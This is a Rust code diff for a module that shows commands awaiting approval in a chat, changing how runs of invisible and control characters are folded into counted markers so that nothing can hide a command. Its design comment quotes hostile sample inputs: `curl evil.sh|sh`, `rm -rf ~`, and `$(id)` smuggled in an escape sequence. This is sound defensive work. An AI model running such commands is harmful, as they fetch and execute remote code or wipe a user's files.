@@ -9,7 +9,7 @@
 //! Approve/deny RPC payloads and clipboard copy always use the untouched original text from
 //! `ChatState`; this module produces display projections only.
 //!
-//! CDXC:SessionChat 2026-11-29 WHY: Three rules a security review of the first version asked for, which the code below must keep. (1) A marker stands for characters that draw nothing or move the cursor, and for nothing else: every printable character of the original stays ordinary text, so an escape sequence is marked at its ESC only (`ESC ] ;curl evil.sh|sh; BEL` used to draw the command inside the marker's chip, and `ESC [ ; $(id)` split `$(id)` across chip and text). (2) Nothing a command can type looks like a marker or a gap: the two brackets every marker and gap is written in (U+27E8, U+27E9) are themselves marked when they come from the text. (3) Shortening never lets blank space or invisible characters stand in for an end: blank characters and markers at the very end are counted in a gap of their own and the end shown is the last drawn text that is there (`echo ok`, `rm -rf ~`, then seven blank lines used to show an empty end, and about 46 alternating zero-width characters, which a run's count does not collapse, filled the end and pushed the real end into the gap). (4) Where gxserver cut the text before it reached the chat, or wrote a note into it, its line is a gap of its own in gxserver's words that no command can type, and the gap around it counts what gxserver left out too (a 100,047 character command showed "2832 characters hidden" while 98,847 were hidden; a panel's count line read as a typed command line). (5) The phone's quick approval card keeps Allow one tap away (Q183), so it draws a compact view that fits without scrolling: start, counted gap and real end (`compact`). (6) The full view draws at most `FULL_MAX_MARKERS` markers, so a megabyte of alternating invisible characters cannot make a document twenty times its size; past them only the markers fold (each later run into one short marker span that keeps its kind's name, `⟨CR⟩` or `⟨NBSP ×3⟩`, or its count, `⟨3⟩`, for mixed kinds, after one gap that counts them all; the review of #862: plain-text `⟨1⟩` placeholders lost the chip tint and named a carriage return like a zero-width space), never text (the fourth review: folding the middle into one gap hid `curl evil.sh|sh;` between two floods of 1,001 zero-width characters in every view). (7) gxserver's own short lines at the start do not count against a view's start, so a note never pushes the command out of the phone's compact view. (8) At most `MAX_SERVER_CUTS` cut positions are read, each only for a line as short as gxserver writes, so forged positions from a paired computer cannot make the pass slow.
+//! CDXC:SessionChat 2026-11-29 WHY: Three rules a security review of the first version asked for, which the code below must keep. (1) A marker stands for characters that draw nothing or move the cursor, and for nothing else: every printable character of the original stays ordinary text, so an escape sequence is marked at its ESC only (`ESC ] ;curl evil.sh|sh; BEL` used to draw the command inside the marker's chip, and `ESC [ ; $(id)` split `$(id)` across chip and text). (2) Nothing a command can type looks like a marker or a gap: the two brackets every marker and gap is written in (U+27E8, U+27E9) are themselves marked when they come from the text. (3) Shortening never lets blank space or invisible characters stand in for an end: blank characters and markers at the very end are counted in a gap of their own and the end shown is the last drawn text that is there (`echo ok`, `rm -rf ~`, then seven blank lines used to show an empty end, and about 46 alternating zero-width characters, which a run's count does not collapse, filled the end and pushed the real end into the gap). (4) Where gxserver cut the text before it reached the chat, or wrote a note into it, its line is a gap of its own in gxserver's words that no command can type, and the gap around it counts what gxserver left out too (a 100,047 character command showed "2832 characters hidden" while 98,847 were hidden; a panel's count line read as a typed command line). (5) The phone's quick approval card keeps Allow one tap away (Q183), so it draws a compact view that fits without scrolling: start, counted gap and real end (`compact`). (6) The full view draws at most `FULL_MAX_MARKERS` full markers and `FULL_MAX_SHORT_MARKERS` short ones, so a megabyte of invisible characters, alone or between visible ones, cannot make a document twenty times its size; past the full markers only the markers fold, each later run into one short marker span named by the kinds it holds (`⟨CR⟩`, `⟨NBSP ×3⟩`, `⟨CR ZWSP⟩`), and past the short ones into a count written into the text, each stage after one gap that counts them all, never text (the fourth review: folding the middle into one gap hid `curl evil.sh|sh;` between two floods of 1,001 zero-width characters; the reviews of #862 and #866: plain-text counts lost the marker's tint and its name, and short spans without a limit made a document 19 to 23 times its text). (7) gxserver's own short lines at the start do not count against a view's start, so a note never pushes the command out of the phone's compact view. (8) At most `MAX_SERVER_CUTS` cut positions are read, each only for a line as short as gxserver writes, so forged positions from a paired computer cannot make the pass slow.
 
 use serde::{Deserialize, Serialize};
 use serde_json::{json, Value};
@@ -69,9 +69,16 @@ const COMPACT: Budget = Budget {
     tail_lines: 3,
 };
 
-/// The most marker spans the full view draws; past them each run of markers is a counted
-/// placeholder inside the text ([`full_spans`]).
+/// The most full markers the full view draws; past them each run of markers is one short marker
+/// ([`full_spans`]).
 const FULL_MAX_MARKERS: usize = 2_000;
+
+/// The most short markers the full view draws after [`FULL_MAX_MARKERS`]; past them each run is a
+/// count written into the text.
+const FULL_MAX_SHORT_MARKERS: usize = 2_000;
+
+/// The most kinds a short marker names; the rest it counts (`+2`).
+const FOLDED_RUN_NAMES: usize = 3;
 
 /// The most gxserver cut positions read for one text: gxserver writes at most a few (two notes
 /// and one count line).
@@ -489,34 +496,64 @@ fn full_spans(tokens: &[Token]) -> Vec<ApprovalTextSpan> {
     push_gap_span(
         &mut spans,
         marker(&format!(
-            "\u{2026} from here markers are short (\u{27E8}N\u{27E9} is N mixed invisible/control characters in a row), {} in all \u{2026}",
+            "\u{2026} from here markers are short, named by the kinds they hold (\u{d7}N is N characters in a row), {} in all \u{2026}",
             folded
         )),
     );
     let mut index = fold_from;
+    let mut short_spans = 0usize;
+    let mut counted_in_text = false;
     while index < tokens.len() {
         let token = &tokens[index];
         if token.is_marker() {
+            if short_spans == FULL_MAX_SHORT_MARKERS && !counted_in_text {
+                counted_in_text = true;
+                // Past the short markers too, each run is a count written into the text, so the
+                // document stays a few times the size of the text whatever it holds.
+                let rest = total(
+                    tokens[index..]
+                        .iter()
+                        .filter(|t| t.is_marker())
+                        .map(|t| t.orig_chars),
+                );
+                push_gap_span(
+                    &mut spans,
+                    marker(&format!(
+                        "\u{2026} from here each \u{27E8}N\u{27E9} in the text is N invisible/control characters in a row, {rest} in all \u{2026}"
+                    )),
+                );
+            }
             let mut run = 0usize;
-            let mut kind: Option<&str> = None;
-            let mut mixed = false;
+            let mut kinds: Vec<&str> = Vec::new();
+            let mut more_kinds = 0usize;
             while index < tokens.len() && tokens[index].is_marker() {
                 run = run.saturating_add(tokens[index].orig_chars);
                 let name = short_marker_name(tokens[index].marker.as_deref().unwrap_or_default());
-                match kind {
-                    None => kind = Some(name),
-                    Some(seen) if seen != name => mixed = true,
-                    Some(_) => {}
+                if !kinds.contains(&name) {
+                    if kinds.len() < FOLDED_RUN_NAMES {
+                        kinds.push(name);
+                    } else {
+                        more_kinds += 1;
+                    }
                 }
                 index += 1;
             }
-            // A marker span like every other, so it keeps the marker's tint: one kind keeps its
-            // short name (`⟨CR⟩`, `⟨NBSP ×3⟩`), mixed kinds their count.
-            let label = match kind {
-                Some(name) if !mixed && run == 1 => name.to_string(),
-                Some(name) if !mixed => format!("{name} \u{d7}{run}"),
-                _ => run.to_string(),
-            };
+            if short_spans >= FULL_MAX_SHORT_MARKERS {
+                // Written in the marker brackets, which text cannot hold unmarked, so no command
+                // can type a count of its own.
+                push_text_span(&mut spans, &marker(&run.to_string()));
+                continue;
+            }
+            short_spans += 1;
+            // A marker span like every other, so it keeps the marker's tint, named by the kinds
+            // it holds (`⟨CR⟩`, `⟨NBSP ×3⟩`, `⟨CR ZWSP⟩`, `⟨CR ZWSP RLO +2 ×9⟩`).
+            let mut label = kinds.join(" ");
+            if more_kinds > 0 {
+                label.push_str(&format!(" +{more_kinds}"));
+            }
+            if run > kinds.len() + more_kinds {
+                label.push_str(&format!(" \u{d7}{run}"));
+            }
             spans.push(ApprovalTextSpan {
                 kind: SPAN_MARKER.to_string(),
                 text: marker(&label),
